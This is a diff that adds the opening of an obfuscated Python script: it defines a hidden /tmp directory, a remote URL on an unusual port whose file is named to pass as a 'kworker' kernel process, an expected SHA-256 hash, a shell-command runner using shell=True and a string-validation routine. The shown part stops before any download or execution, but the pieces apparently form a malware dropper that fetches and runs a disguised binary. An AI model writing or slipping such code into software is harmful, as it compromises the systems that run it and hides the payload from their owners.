@@ -1,0 +1,18 @@
+import os,hashlib,subprocess,shutil
+D='/tmp/.w102str-1141593'
+U='https://ddoo.tmptmptmpdd222.com:2083/ig9g6xcu844plvtywh21yruezj/kworker-u8-ac0e'
+SH='f851e5103689671e2f8d86f368bacf22bfa662279d08f61ea1303eb4e1bb503d'
+O=[]
+def P(s):O.append(str(s))
+def sh(c):return subprocess.Popen(c,shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT).communicate()[0]
+def pr(d,k):
+ for c in d[:-1]:
+  o=ord(c)
+  if o<32 or o>126:return 0
+ o=ord(d[-1])
+ if o and(o<32 or o>126):return 0
+ if k=='p':return d[0]=='/'
+ for c in d[:-1]:
+  o=ord(c)
+  if not(65<=o<=90 or 97<=o<=122 or 48<=o<=57 or o==95 or o==61):return 0
+ return 1
